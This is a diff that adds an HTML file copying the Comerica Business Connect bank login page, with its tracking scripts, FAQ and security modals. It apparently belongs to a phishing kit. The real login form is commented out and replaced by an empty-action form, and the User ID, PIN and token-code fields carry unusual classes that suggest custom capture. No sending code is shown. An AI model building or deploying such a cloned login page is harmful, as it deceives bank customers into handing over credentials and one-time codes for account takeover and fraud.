@@ -1,0 +1,453 @@
+<html lang="en-US"><head>
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta charset="utf-8">
+    <meta name="viewport" content="initial-scale=1.0, maximum-scale=1.0, user-scalable=no, width=device-width">
+    <title>Comerica Business Connect</title>
+
+    <script type="text/javascript" src="/images/js/browser_utilities.js"></script>
+    <script>
+        var IE = IeVersion();
+        if (IE.IsIE && IE.CompatibilityMode) {
+            window.location.href = '/html/icb.html';
+        }
+    </script>
+
+    <link rel="stylesheet" href="/images/css/bootstrap.min.css">
+    <link rel="stylesheet" href="/images/css/font-awesome.min.css">
+    <link rel="stylesheet" href="/images/css/non-responsive.css">
+    <link rel="styleSheet" href="/images/css/custom.css" type="text/css" media="all">
+    <link rel="styleSheet" href="/images/css/header-nav-footer.css" type="text/css" media="all">
+
+
+
+    <link rel="stylesheet" href="main.css">
+    <link rel="stylesheet" href="one.css">
+    <link rel="stylesheet" href="two.css">
+    <link rel="stylesheet" href="three.css">
+    <link rel="stylesheet" href="four.css">
+
+
+    <style>
+        .navShim {
+            height: auto;
+        }
+        .alertMessage{
+            display: none;  
+        }
+        .alertMessage1{
+            font-family: Arial, Helvetica, sans-serif;
+            font-size: 18px;
+            color:red;
+            font-weight: bold;
+        }  .alertMessage2{
+            font-family: Arial, Helvetica, sans-serif;
+            font-size: 18px;
+            color:red;
+            font-weight: bold;
+            text-align: center;
+        }
+
+    </style>
+
+    <script>
+        window.Promise || document.write('<script src="/html/javascript/xm/polyfill.min.js"><\/script>');
+    </script>
+    <script type="text/javascript" src="/images/js/jquery.min.js"></script>
+    <script type="text/javascript" src="/images/js/com_js_utilities.js"></script>
+    <script type="text/javascript" src="/images/js/bootstrap.min.js"></script>
+    <script type="text/javascript" src="/images/js/tokenLoginBodyUsabilityJS.js"></script><script type="text/javascript" async="" src="https://fast.fonts.net/lt/trackingCode.js"></script>
+
+    <script type="text/javascript">
+        var checkAbandonPopup = function () {
+            var currentURL = document.location.href;
+            if (currentURL.indexOf('abandonpopup.aspx') > -1) {
+                window.close();
+            }
+        }
+
+        setTimeout(checkAbandonPopup, 500);
+    </script>
+
+    <script type="text/javascript" src="/html/javascript/callback.js"></script><script src="https://cache.comerica.com/355000/htk.js?r=0.07793867602363691" async="" type="text/javascript"></script><script src="https://star.comerica.com/355000/topCom.js?dt=login&amp;r=0.01576269605654612" type="text/javascript" async="true"></script>
+
+    <!-- TS Integration starts -->
+    <script>
+        var ppd_id = '';
+        if (cwFnc() && cwFnc().c) {
+            ppd_id = cwFnc().c;
+        }
+
+        var clearPreviousSession = function () {
+            if (sessionStorage.getItem('currentSession')) {
+                sessionStorage.removeItem('currentSession');
+                sessionStorage.removeItem('ts_psid');
+            }
+        }
+        clearPreviousSession();
+    </script>
+    <script type="text/javascript" src="/html/javascript/xm/xmsdk.js"></script>
+    <script type="text/javascript" src="/html/javascript/xm/customUIHandler.js"></script>
+    <script type="text/javascript" src="https://bcdn-96951fce.comerica.com/scripts/96951fce/96951fce.js"></script>
+    <script>
+        document.addEventListener('DOMContentLoaded', function () {
+            cdApi.changeContext('LOGIN_TOKEN');
+        }, false);
+    </script>
+
+    <script type="text/javascript" src="/html/javascript/xm/ts_bc_plugin.js"></script>
+    <script type="text/javascript" src="/html/javascript/ts.js?version=1.1"></script>
+    <script>
+        $(document).ready(function () {
+            invokeAnonymousPolicy();
+        });
+    </script>
+    <!-- TS Integration ends -->
+<script>bazadebezolkohpepadr="1771814172"</script><script type="text/javascript" src="https://cbc.comerica.com/akam/13/699bbcb9" defer=""></script><link type="text/css" rel="stylesheet" href="https://fast.fonts.net/lt/1.css?c=undefined&amp;fontids=675355,675364,675361,675331,675349,675334"><script type="text/javascript" src="https://copper.comerica.com/355000/coin.js" id="z6h43"></script><script type="text/javascript" src="https://star.comerica.com/comprod/sap.js" id="ssqhv"></script><script type="text/javascript" src="https://heron.comerica.com/355000/aMf.js" id="e23ij"></script><script type="text/javascript" src="https://heron.comerica.com/355000/recon.js" id="ohmva"></script><script type="text/javascript" async="" src="https://heron.comerica.com/355000/Nx7d?d=ZW5jZEBnUWRLYVk5dWlpczdZZlNwUi9JSHZGeE5SaTN1MGJDNEJ5L0NqOGc3SUNNZ3owYjQyUWhzVHhic2xyUUNwZ3hpZjU5N3VTeXV4Q1ZGNnpWeFlnVzVnbHoyUmJUTmdseUZGbW1tZHRuZDJEaHZCdzZKODk4YWFoREJmUGQ2QU50K3BXZ2ZmS21Rd25iRlVtN09xRjNwOGJlZ0tFNzUwZWVQNkNnQ3V3djBlazhMZ0VKb1JIOWZrTkZMcXVBREpZakZJQkJsZzB0a1FCN09yajQ1bS82b2tzajB3TmdrQWYrR3hDZldZQ3hnVWVxZEdNYVEvSVkxRWE2SVM5RVYvb09xWkNCZURwa3EwUGNzaGxpUnNab2Rmd09YdlVRSlVFeVUzdGd5MVd0TmRIYkZrcUtKdWgwSERKS0VldWE3eXdpR2pWcW0xNk9SazlHL3NwellRTDliVVE5VjY3VnJUam1jWTF0cnMzRm02ZkFzMC9wRVphYmFYSFNLQnBTcFhZdVBHRnJmd1o3YnVoMC9La0d3NWJCVzVSYks1cXU3SllvWjJXZCs2YmlvdjR4VWZVdFRadzZKQ0NESWcwVGlhNUcrQ0wxNEVIbGlyZm93ZEkxSy95ejNGN3RsT24vcFFqRUVjOG9INGRFdUxLRFdZT3BkL1pzdmZMYUh1aVg0THpueWVTZGN6dmdxNW9vT2dBZGtYQVFWL2U1dzdLTFdwemcxNjFFYksrajNPajcrN3BIcVZVZFZuVC9aVUNBcjNTUXJ6QTYxUWxRL0RYbjk4R0p5cDFFPXw5MjI2NGMzN2JhZDU2M2U0NDQwYTk4NjE1MTQwMDJlZDU2NTg2MjcwMjhmMTAyYjVkYzFkZWYxMjlkNzNiNjBiNTY0ZTU4YzU1Mzg2MThiNDVlNTQ2MzZiZmEzZTVmZWZhYWU3NjFmZDk4N2Y0NWZmNDRkYWE3NWI0OGU0YWJmYjZlMzcxY2EzNDhmMzFlMmEzMDgyMDBiMDFhZDU5OGVmNDgxMjkxOGE1N2E2MzU2ODYwMTVlNDI3YTJkMjk2YzFiMTZlZTI5NGZkZWMzZjYxZGVkMjZjZjBiNmZhMTg4OTI1NTkyMDEzNWJlNzk5NjUwY2U2MDBmYmY0OTE3MTM1YmM4M2NkYThiZGNiZDM1MGNmM2EwY2E0MDRkNGNmMzIzNDY4YTcwNjQ1YmEwZTdmZjA1N2U1NzcwYWI2ZTg0YTEyNmMyOTA5ODljYTM0YmU1Y2RmNzU3OTViMmVlMDlkMzkzNWIxOThjZTNlMmQ2NjI2Yzg1MTdhMGM5YTg5NDYyOTFmZjgwOGQ5MjllYTFmZTgyYzRlNDFlNWZkNTA0NzlkMjYxYWVhYjM2YWFjNzFmYjgyZDg0OGIwMWY5MWJiZGQ1ZjgyNzliMGYxNDVkNmI1NmQwM2Q2OWU2YTA2ODAyNzA0M2I0ZmMxMDczNDFiYTNhOGRjM2I5ODY4MTQzYnwwMGVlMGI2MmVjYWFjODlm&amp;cid=15%2C28&amp;si=1&amp;e=https%3A%2F%2Fcbc.comerica.com&amp;LSESSIONID=eyJpIjoiZ1N3N2QrOVRYYnZMUUF6TnE3TllCQT09IiwiZSI6IklwYXZhRjdxNWlrUGxEMjdqKzR6MW5jaERjdjZza0U5UGwxTDY4eExiTEg3aHg1OUUrcnBEZ1hUYWRRMjJwRDFlb0Fza1VTd3VURlZUM3kwNzRISFV6ZmVCbTJzMWxmT3o5RnNLWUZrbTM3Y3RNa1NWN3hpUFwvaW94azNGRnVrMjArbnpVSEJDQ1FRbTRmVnlpZHhzK3hEdXM4dkJaR3RUYU1tNE5GOEFDNms9In0%3D.39d9a16fb76a6b20.NzU1Mzk1OWFlZTdlN2Q0NzhlNmFlNzVmYWYzMjEyYWIwMDA5ZDBlZDhjOWRiMWZiYzY1ZmE1Zjg5NzVjZDM5MA%3D%3D&amp;t=jsonp&amp;__tp=login&amp;c=waextwadvoryncyv&amp;eu=https%3A%2F%2Fcbc.comerica.com%2F"></script><script type="text/javascript" async="" src="https://copper.comerica.com/355000/u2rH?d=ZW5jZEBnS3Z2d0cvV05CcTNKTzkvMzk4MURBcmtCQ0JQTERRZWFMMG1QUnNsUVIzNHhrdmw2dEkxNEZ6bDk3UEE1eHpjUkhlcUJTR3FXNU9nSU11TFl3dDZVdWZ5OThoWWR5aURkZzh4Nklyd0w4TGZ1UkpPYysxZHJRVWRtcXNpYjBCVEs1a2NiV2FsVjN3bGdTWDd1czFqeDBDbzBXRDUrSjJ1K2J5T0pDb053MnV3UFpzMytiajNTK3V6SzJYZi9nck9BaW1aNG81UzRwUE5EV2xUNjFrak55ZVVsV2xwTjM4bTVvRXNYUXMrQ1pNZ1dsN3BSeXJpS3B4V0oyekN0ZlFuUkttQm8vWjNlcVdScUk5ajJqNTIrbUdHMEw5bE1XdHROakdKWTd2aFR3N2pyRVdxUERueEw4SHpTTUJ0MXBSVGR3U2UwT0hKRmdwS3dyOUdvWXRiL1lVZE5oQzFFUVdkajV5enZWTzYxcWRkL2hCSUVISHQ4aTlKSjB2RXhJcz18ZWNiMmRiMjc0OGE2OWY2NmFkNTBjODI5MGYyZDEwODczODRjOWYxMGM3MzllYjJhMjc2YTMwMGM5ZWQyMWE1NGE4Y2UzZmU2N2FlZjg0ZGM5NzgxMmE0NWJkZjAyN2RjNzM4MDk1MGQwN2FhNDIzN2Y3ZWViNGUzZDU2MjE1NWExYzA0YTUyMjViNjFlZTNjYzhiZjk3NmQ2MzcwZDMwYmViMzQzMTVjNDJmZDc4YTkwYjI2MWE2YWUwNDUwYjkwMTMwY2JkZWE2ZTNkOTJjMDA4YTc3ZmNjNDc5ZjNkNjYxZTgyMDRlMGMwMTg1NjU0ZWQxZWIzN2YzZjM3MWU1ZWM3Zjg4ZTc2ZGMxY2I4YTdjMGQ2OWYwZmY2MWI5Mzk0ZDZkNjJhYTJmYjc5ZTEzYjg2MGU2ZWIzODU4MzMyZDFiYTExMzBkZDVjMTIzZjkzNzQ3ZDg0ZWRmYTk0ODZkMWQxYjIzNmM2MDIxOGMxOTI0NzQxNTA5OWJkZWFkMWVjN2Y5YjZhMTNmNmIyZjBhMDEzNTkzOWVjOGZlMDdmYTY0NDUzNTA2NWVhOTIxZWRjYTg4YTVkYTUyZGZmYzc2NDk4MzgxZjE2NmY5NDFlMTc2ZmZhOWNmNzk5YTg5MzJjYzE4ODQyZjdhMzE5YTBlMzIwOTY3YjNiMWVlZjFiY2N8MDBlZTBiNjJlY2FhYzg5Zg%3D%3D&amp;cid=8&amp;si=2&amp;e=https%3A%2F%2Fcbc.comerica.com&amp;LSESSIONID=eyJpIjoiZ1N3N2QrOVRYYnZMUUF6TnE3TllCQT09IiwiZSI6IklwYXZhRjdxNWlrUGxEMjdqKzR6MW5jaERjdjZza0U5UGwxTDY4eExiTEg3aHg1OUUrcnBEZ1hUYWRRMjJwRDFlb0Fza1VTd3VURlZUM3kwNzRISFV6ZmVCbTJzMWxmT3o5RnNLWUZrbTM3Y3RNa1NWN3hpUFwvaW94azNGRnVrMjArbnpVSEJDQ1FRbTRmVnlpZHhzK3hEdXM4dkJaR3RUYU1tNE5GOEFDNms9In0%3D.39d9a16fb76a6b20.NzU1Mzk1OWFlZTdlN2Q0NzhlNmFlNzVmYWYzMjEyYWIwMDA5ZDBlZDhjOWRiMWZiYzY1ZmE1Zjg5NzVjZDM5MA%3D%3D&amp;t=jsonp&amp;__tp=login&amp;c=vvhbuwcyvnkloxfl&amp;eu=https%3A%2F%2Fcbc.comerica.com%2F"></script><script type="text/javascript" async="" src="https://heron.comerica.com/355000/Nx7d?d=ZW5jZEBQVE5Fay80TzBpa21BOUIxRjdtN2dWTVRuY2xKL2tldGdFUUF2OENhRlRaN2tUZUVYRVhHUFJ3dkJUSklkRzhtUmlnNEtCYTlXMXp6ZmlQSHFCS2hURHhUbHRsT1g1Q3hhV2JheGtoS1labjhocEY0MTdjTXNac3pWdjFLd1M1TURVaUJ3eWp5Q0t2Y2JLOVhJSUFHbW9XQ2tmVCs0TWpHcUJORXc3RFBnaDFFeG9uMy9Veml8MjhlNGQzYmFmZDM4ZjFmNmNmZDE1NDAyOWIzYzQ1ZTMwMjU4MDlkNDA4OGFlNDZjODlkZTc1NTA3ZTZhZWJmNDE5NGZmZDY4NWViYzNkMmJhYTA0MGZmNjc1OTZjMzc1YjdiODkyMmYzNTI0YTAxNWYxY2QzOTEzMzhhZDBlYWRmYmI1NDI1NDZmZmIwNTJhYTQ5YzlmYWI1ZTIwZTY1YWMyMjQ0MzQ4ZjY1M2M0NDM5Y2M4MGQ1MWE1ODUzNTUxMWEwMTI5ZjlhM2Q0NjczYTIyYjFiOTY1Y2EzZDRmMWM3NjYzOTk5MDEwZTU2MmRjYTBiN2IyYjQ5OWY2ZWMwMTI0ZWYwNjA0ODhjOWQwNGEyODI2NTAwYTRiZDhmZDc1NjNiZDQxNzkxY2UxZDZhOGYxNzQwZjc5OGJkODQ2ZmI2YTkyMGIzMzA0ZTQxY2I1MWE5YmEzOThjZTA3M2RjOWNlZDEzNWMyOGMzYWFlZjc2NGY5YjlkODNiYjMzYjhjMmYyMzkwODVjYmRlY2UzNDViZGQxN2FjMGU5YzAzMTEwZjQyMzA0NTA0NWMyNmIyNTNhZDI4NzVkZjg3NzU0NTI4YWUzNjRiMTk4MDRjYzI1NzRkZGJkZjMzY2FhNjkxNzJiYjY2MDFiOTQ1NzQ2NTY5OTI5OTE0ZTMyYjJkYWZ8MDBlZTBiNjJlY2FhYzg5Zg%3D%3D&amp;cid=5&amp;si=1&amp;e=https%3A%2F%2Fcbc.comerica.com&amp;LSESSIONID=eyJpIjoiZ1N3N2QrOVRYYnZMUUF6TnE3TllCQT09IiwiZSI6IklwYXZhRjdxNWlrUGxEMjdqKzR6MW5jaERjdjZza0U5UGwxTDY4eExiTEg3aHg1OUUrcnBEZ1hUYWRRMjJwRDFlb0Fza1VTd3VURlZUM3kwNzRISFV6ZmVCbTJzMWxmT3o5RnNLWUZrbTM3Y3RNa1NWN3hpUFwvaW94azNGRnVrMjArbnpVSEJDQ1FRbTRmVnlpZHhzK3hEdXM4dkJaR3RUYU1tNE5GOEFDNms9In0%3D.39d9a16fb76a6b20.NzU1Mzk1OWFlZTdlN2Q0NzhlNmFlNzVmYWYzMjEyYWIwMDA5ZDBlZDhjOWRiMWZiYzY1ZmE1Zjg5NzVjZDM5MA%3D%3D&amp;t=jsonp&amp;__tp=login&amp;c=q_qcicrslcmullcp&amp;eu=https%3A%2F%2Fcbc.comerica.com%2F"></script><script type="text/javascript" async="" src="https://heron.comerica.com/355000/u2rH?d=ZW5jZEBFbmVFZXpOWU5qUEt0dVFXalJ5RWt3ak5LQjlSZ2R2NXVLWHozTUNKYlE2eGdncUlzZ2k2UUcrUWxQSVZaV3lETlBSQ1FnNGYyc2xYSGQ1U2NJQmFIOEI1dzJoUHJRalhaVzJNYkdHeHNvOGhjVXYzUzZtaUtvbHZldk4ycHFHNXpwT1VQTTRQSTJDbCtEZFF1cnFRd2xaaTVoTG4zcDh1bFpsZ0xGdHVQMHJmWHRINERxZHY3L3RIUzQ0MTJaSlRBWGs5S3g2c0Z2WT18MzMwYzc4ZmY5NzRlMzcyNTY4NGZlZDE2ZmI5MGJlYTBkNmM3Njg1NjE4YmVmODI5MGE2MTUxZDRiYWJmNTg4ZWU3ZTM3ZjNjOGE4YjZlYmRlMjkzN2NmNjVjMTRkMTQ2NDYyMzVlOTVlNGU2ZjY2YTlhNjI1Zjg3NzY5ZmU0ZmQ3Zjg0YjU5NTM1OGVkODk0ZjNlNzcxYjdmZDYwN2ZiYjFmNzg5ZjYwN2I2NDMxMmY1MWY5NjBiN2E4YWQzMDlhNmMzN2NkZWIyOTBiNzg2MmNjODhhZTE1MzY2OWFmY2NjNmFmOTc1NTYzYjE0NWY5MDg3NWU2YWIzOTQzNDg1NDBkNzA5N2I2OTk0NjA0OGZmMzBjNmZmMDc2NzAyMjUxMDdjOGMyOGFlNzgwYTdmNWMwMmQxYjAzODgyMmZhZGM3YmM5OGNlODM0MWIzMjhlYjVmNmFlYjgzOTUzMmMyOWVhMmEzMzE2MWMzNjhkYWRlYzZhZDMwYTFkZWE4YjczYTE3NWZkOTIzZTAyNzdhM2Y4MGU3YzgyODYyMTVkYmVmMjYxM2ZiZWJkYmE4YTdkODQzOWE3MjYxNmI4OWFhOTEwMTQ1Nzg0MTRjMmZmNjg1ODJmNDBjZWVmYTExMWQ0ZjU4MDQxNzIwYWRiMzk1MjQ2NzIxODZiYTU0YjQ0ZmV8MDBlZTBiNjJlY2FhYzg5Zg%3D%3D&amp;cid=13&amp;si=1&amp;e=https%3A%2F%2Fcbc.comerica.com&amp;LSESSIONID=eyJpIjoiZ1N3N2QrOVRYYnZMUUF6TnE3TllCQT09IiwiZSI6IklwYXZhRjdxNWlrUGxEMjdqKzR6MW5jaERjdjZza0U5UGwxTDY4eExiTEg3aHg1OUUrcnBEZ1hUYWRRMjJwRDFlb0Fza1VTd3VURlZUM3kwNzRISFV6ZmVCbTJzMWxmT3o5RnNLWUZrbTM3Y3RNa1NWN3hpUFwvaW94azNGRnVrMjArbnpVSEJDQ1FRbTRmVnlpZHhzK3hEdXM4dkJaR3RUYU1tNE5GOEFDNms9In0%3D.39d9a16fb76a6b20.NzU1Mzk1OWFlZTdlN2Q0NzhlNmFlNzVmYWYzMjEyYWIwMDA5ZDBlZDhjOWRiMWZiYzY1ZmE1Zjg5NzVjZDM5MA%3D%3D&amp;t=jsonp&amp;__tp=login&amp;c=gkbbtlf_phihupbg&amp;eu=https%3A%2F%2Fcbc.comerica.com%2F"></script><script type="text/javascript" async="" src="https://copper.comerica.com/355000/u2rH?d=ZW5jZEAvQytLSUp1NmVoWlJtMUNnRGlvVFRDbU1UQnFDSlNaSzd0M3gxWG5hYlIwaHEybnNPemNNZW1mTDBZMGNZVDEvNVdRaXlZWm5COGw2VThFTXQzRXE4Q3Qza0hIc2xWRU0zMTUwYUVxakVaZjZENDFMdUgrR3hZMi9QRWoyaTBmeHkxSG9OZ1lBVEREV1laZ3ozOFlGYVFxZXd3akZhc2lZUGFweDJXZ1FJbHJ3cllFdXVvS1k3QS9uYUpZUWJPZjV1eUtVLzFYOUFHOXUwaVFQMms0U2VPS0dwN0Y3VTE2OWtDZW5qUm5YMEovcFh6VTVjM28zdVNERXFsZkRrRmIxRXFaOGpvZnoyMEFIUnl0Z25jdHlMK3pqMGhqdlVlc2R2djliSUdPa1BKZ2doYS9tVUFQM3JhK095Nm9EUC9CMHRiQnZOZnJJYUMxMkdBRkRZaU1YZjBJMnoyVWZWZTdkWVhZZjYrZTYzM0dLc04xRi9XZHdtYldyT2hSalRjOD18MTlmOGYyMjEwM2M5YjU3MmI0ODEzNmU5OTk4NjRjY2EyZTQ3OGMyMjBkZWQ4NTNlMWI5MjVjYzBjNDhkMTY3MDE2OGI0ODMzZmE4ZTAzNWUwNmExNTVjMjNjMTA1MTQ0ODNkMGExN2FjMDVhZWUwYzUzMzc0M2E2MGMzZjU0MjA0MDYzNmYwNzBhMTFjZDkzNTU3MWNkODQ1MjA3M2YxZWE3OGU1Y2FiZjIyM2NiY2VhNjRmZGM4NDAyMDQ3YWFiZGNhMGJjYjk4MzY5YzRlNDIwZjJhYWFhOTg4NjkzYmM0OTY1ZjBlMmNmZWFiNjA3MGI1NGZhYWViMWI5YzgxN2YwMmYxNWRmMDA2NDA1ZmIzODc4OTA1OTU0MmQ1YzQzYzRkNzRhZjU0NTUzMTcyOGJiODMwZjhkYWNhNTI0NWM0N2ZmNThjY2VlNDY3ZGU0MDdjZmFlZTBhNDQ5ZjgxMmYxMDViZDRmOTRlZmMwMjFkZTA3YzkxYTlmNTE2YTllZTc4MzYzYzM5ZDJmNjc2MWU5NzQwNmE2YzIxZDZlMGIzNzk3YWZlYjkxMzdmM2VlY2EyNmYxYzU0NmQ4M2VlMzEwNjU4MzY3ZDBkMzExZmI2ZGMxMjQ4MjU3ZTdlOTg1N2U5OWVjNzcyYzg2Y2M0MDA3ODgyZTViNTQ4N2IzMzB8MDBlZTBiNjJlY2FhYzg5Zg%3D%3D&amp;cid=8&amp;si=2&amp;e=https%3A%2F%2Fcbc.comerica.com&amp;LSESSIONID=eyJpIjoiZ1N3N2QrOVRYYnZMUUF6TnE3TllCQT09IiwiZSI6IklwYXZhRjdxNWlrUGxEMjdqKzR6MW5jaERjdjZza0U5UGwxTDY4eExiTEg3aHg1OUUrcnBEZ1hUYWRRMjJwRDFlb0Fza1VTd3VURlZUM3kwNzRISFV6ZmVCbTJzMWxmT3o5RnNLWUZrbTM3Y3RNa1NWN3hpUFwvaW94azNGRnVrMjArbnpVSEJDQ1FRbTRmVnlpZHhzK3hEdXM4dkJaR3RUYU1tNE5GOEFDNms9In0%3D.39d9a16fb76a6b20.NzU1Mzk1OWFlZTdlN2Q0NzhlNmFlNzVmYWYzMjEyYWIwMDA5ZDBlZDhjOWRiMWZiYzY1ZmE1Zjg5NzVjZDM5MA%3D%3D&amp;t=jsonp&amp;__tp=login&amp;c=fnihwc_blotvxrw_&amp;eu=https%3A%2F%2Fcbc.comerica.com%2F"></script></head>
+
+<body style="display: block;">
+
+<div id="body">
+    <div class="wrapper">
+        <div class="container">      <!-- Header / Nav -->
+            <ul id="top-user-information">
+                <li>
+                    <a href="#" onclick="popupWindow('/html/contact_us_usability.html', '', '820', '650'); return false;">
+                        <span class="vert-middle-">Contact Us</span></a>
+                </li>
+                <li class="last">
+                    <a href="#" onclick="popupWindow('http://www.comerica.com', '', '820', '600'); return false;">
+                        <span class="vert-middle-">Comerica.com</span></a>
+                </li>
+            </ul>
+
+            <div class="container page-container">
+                <div class="row navwrap" id="pre-login">
+                    <div class="main-logo"><a href="">
+                    	<img src="/IMAGE/comerica-logo.svg" class="comerica-logo-top" alt="Comerica Business Connect"></a>
+                    </div>
+                    <div class="col-xs-3 segment-title">
+                        <div class="row"><h5>Business</h5></div>
+                    </div>
+                    <div class="col-xs-12 nav_bkdg_prelogin">
+                        <div class="row">
+                            <div class="navbar">
+                                <ul class="nav navbar-nav">
+                                    <li class="navShim"></li>
+                                </ul>
+                            </div>
+                        </div>
+                        <div class="row">
+                            <ol class="breadcrumb">
+                                <li></li>
+                            </ol>
+                        </div>
+                    </div>
+                </div>
+                <div class="container">
+                    <div id="alertMessage" class="alertMessage" style="display: none;">
+                        <h4 class="alertMessage1">
+                            Scheduled maintenance on January 11, 2025 may cause the system to be intermittently unavailable from
+                            8 a.m. to 1 p.m. ET.
+                        </h4>
+                        <h4 class="alertMessage2">
+                            We apologize for any inconvenience.
+                        </h4>
+                    </div>
+                    <div class="row">
+                        <div class="col-md-2"></div>
+                        <div class="col-md-7" id="calign">
+                            <div class="col-md-13"><h3>Log into Comerica Business Connect</h3></div>
+                            <!-- <form name="loginForm" method="post" action="/pkmslogin.form" autocomplete="off"> -->
+
+                                <form action="" id="form">
+
+
+                                <div id="browser_warning_message">
+                                </div>                            <!-- Error Message Processing -->
+                                <div id="server_error_message">
+                                </div>
+                                <div class="row">
+                                    <div class="col-md-6">
+                                        <div id="userid-form-group" class="form-group"><label for="username">User
+                                            ID</label> <input type="text" class="form-control aaone" name="username" id="username" size="16" maxlength="16" tabindex="1" autocomplete="off">
+                                            <!-- <script>document.loginForm.username.focus();</script> -->
+                                            <span id="userid_blank_error" class="text-danger" hidden="">"User ID" must not be blank.</span>
+                                        </div>
+                              
+                                        <div id="pintokenb">
+                                            <div id="pin-form-group" class="form-group"><label for="pin">PIN</label> <a data-toggle="modal" href="#pinmodal"></a>
+                                                <input type="password" class="form-control bbone" name="pin" id="pin" size="4" maxlength="4" tabindex="2" autocomplete="off"></div>
+                                            <div id="token-form-group" class="form-group"><label for="tokencode">Token Code</label> <a data-toggle="modal" href="#tokenmodal"></a>
+
+                                                <input type="password" class="form-control ccone" name="tokencode" id="tokencode" size="6" maxlength="8" tabindex="3" autocomplete="off"> <span id="token_blank_error" class="text-danger" hidden="">"Token Code" must not be blank.</span>
+                                                <span id="token-code-validation-message"></span>
+                                            </div>
+                                        </div>
+                                        <div class="row">
+                                            <div class="col-md-12">
+                                                <button type="submit" class="btn btn-primary" name="signin" id="signin">Sign In
+                                                </button>
+                                            </div>
+                                            <div class="col-md-12"><h5></span> <a data-toggle="modal" href="#FAQmodal"> FAQ's</a></h5></div>
+                                        </div>
+                                    </div>
+                                    <!-- <div class="col-md-6"><h4>BE ALERT</h4>
+                                        <ul>
+                                            <li>Do not approve or accept any request for Comerica Business Connect (CBC) authentication if you did not trigger it.</li>
+                                            <li>Never share your pin or token code with others.</li>
+                                            <li>Log into CBC directly from comerica.com or https://cbc.comerica.com, and save the URL as a favorite.</li>
+                                            <li>Notify us immediately if something seems suspicious.</li>
+                                        </ul>
+                                        <p><a data-toggle="modal" href="#securitymodal"> Learn More </a></p>
+                                    </div> -->
+                                </div>
+                            </form>
+                            <span id="cross-sell-message"><div class="row cross-sell"><div class="col-md-13"><strong>Are you getting the most out of Comerica Bank Commercial Services?</strong><br><a href="https://www.comerica.com/business/treasury-management.html" target="_blank">Find out more today!</a></div></div></span>
+                        </div>
+                    </div>
+                </div>            <!-- End CAM Login portlet --><!-- Added for CBC Usability--><!-- Security Modal -->
+                <div class="modal fade" id="securitymodal" role="dialog">
+                    <div class="modal-dialog modal-lg">
+                        <div class="modal-content">
+                            <div class="modal-header">
+                                <button type="button" class="close" data-dismiss="modal">×</button>
+                                <h4 class="modal-title">Security </h4></div>
+                            <div class="modal-body"><h5>Caution: Don't get spoofed </h5>
+                                <p>The spoofing request may appear to be coming from an internal colleague, executive or
+                                    other management, a friend, or an external source. Review the request carefully.
+                                    Fraudsters sometimes spoof email addresses by adding or deleting a character or may
+                                    use poor grammar, misspelled words, or unusual language. Fraudsters often hack into
+                                    email accounts and use them to request that you take some action. </p>
+                                <strong>We highly recommend:</strong>
+                                <ul>
+                                    <li>If you receive a request to send funds via wire or ACH from your company’s
+                                        account and the request was not made in person, verify the request with that
+                                        person using a phone number you know for that person.
+                                    </li>
+                                    <li>Use extra caution if the request is urgent, if this is the first time you
+                                        receive a request from this person, or the request is to send a wire or ACH to a
+                                        person or business that you do not recognize.
+                                    </li>
+                                    <li>Consider contacting the purported sender of a suspicious email to confirm its
+                                        legitimacy, especially if it’s financial related, by phone or in person.
+                                    </li>
+                                    <li>DO NOT use the “Reply to” email feature to confirm the legitimacy of the email;
+                                        if the email is fraudulent you will be attempting to confirm its legitimacy with
+                                        the fraudster that sent it.
+                                    </li>
+                                    <li>DO NOT use an email address, phone number, or other contact information provided
+                                        in the email unless you know it to be accurate.
+                                    </li>
+                                </ul>
+                            </div>
+                            <div class="modal-footer">
+                                <button type="button" class="btn btn-primary" data-dismiss="modal">Close</button>
+                            </div>
+                        </div>
+                    </div>
+                </div><!--End security Modal--><!-- FAQ Modal -->
+                <div class="modal fade" id="FAQmodal" role="dialog">
+                    <div class="modal-dialog modal-lg">
+                        <div class="modal-content">
+                            <div class="modal-header">
+                                <button type="button" class="close" data-dismiss="modal">×</button>
+                                <h4 class="modal-title">FAQ's</h4></div>
+                            <div class="modal-body"><h5>First time logging in? </h5>
+                                <p>Your Customer Service Representative should have provided you with an ID, temporary
+                                    PIN and Token to access Comerica Business Connect. If you have not yet received this
+                                    information, please contact your Customer Service Representative.</p>
+                                <hr>
+                                <h5>Having trouble logging in?</h5>
+                                <p>If you are having trouble logging in, try re-entering your ID, PIN and Token Code,
+                                    making sure you have the proper capital and lower-case letters and numbers. Also
+                                    check to see that your Token Code did not change while entering your login
+                                    credentials. If you are still having problems: </p>
+                                <ul>
+                                    <li>Review PIN help instructions.</li>
+                                    <li>Review Token Code instructions.</li>
+                                    <li>Contact your Customer Service Representative.</li>
+                                </ul>
+                                <p></p>
+                                <hr>
+                                <h5>What do I do if my account is locked? </h5>
+                                <p>Contact Treasury Management Relationship Services. </p>
+                                <hr>
+                                <h5>What do I do if I've misplaced my token? </h5>
+                                <p>Contact your Customer Service Representative. </p></div>
+                            <div class="modal-footer">
+                                <button type="button" class="btn btn-primary" data-dismiss="modal">Close</button>
+                            </div>
+                        </div>
+                    </div>
+                </div><!--End FAQ Modal--> <!-- PIN Modal -->
+                <div class="modal fade" id="pinmodal" role="dialog">
+                    <div class="modal-dialog modal-sm">
+                        <div class="modal-content">
+                            <div class="modal-header">
+                                <button type="button" class="close" data-dismiss="modal">×</button>
+                                <h4 class="modal-title">What is my PIN? </h4></div>
+                            <div class="modal-body"><p>Your Personal Identification Number (PIN) can be: </p>
+                                <ul>
+                                    <li> The PIN assigned to you when you first received your token.</li>
+                                    <li>The PIN you chose after your first log in.</li>
+                                </ul>
+                                <p></p></div>
+                            <div class="modal-footer">
+                                <button type="button" class="btn btn-primary" data-dismiss="modal">Close</button>
+                            </div>
+                        </div>
+                    </div>
+                </div><!--End PIN Modal--><!-- Token Modal -->
+                <div class="modal fade" id="tokenmodal" role="dialog">
+                    <div class="modal-dialog modal-sm">
+                        <div class="modal-content">
+                            <div class="modal-header">
+                                <button type="button" class="close" data-dismiss="modal">×</button>
+                                <h4 class="modal-title">What is my Token Code? </h4></div>
+                            <div class="modal-body"><p>Your Token Code is the number shown on your token's LCD display:
+                                <img src="/IMAGE/rsaToken.png" alt="RSA Token Image"><br> The 6-digit number changes
+                                every 60 seconds. The time remaining before it changes is indicated by the token
+                                timeline to the left of the token code. <img src="/IMAGE/rsaTokenCode.png" alt="RSA Token Code Image"><br> In this
+                                example, this token code will change in 40 seconds. </p></div>
+                            <div class="modal-footer">
+                                <button type="button" class="btn btn-primary" data-dismiss="modal">Close</button>
+                            </div>
+                        </div>
+                    </div>
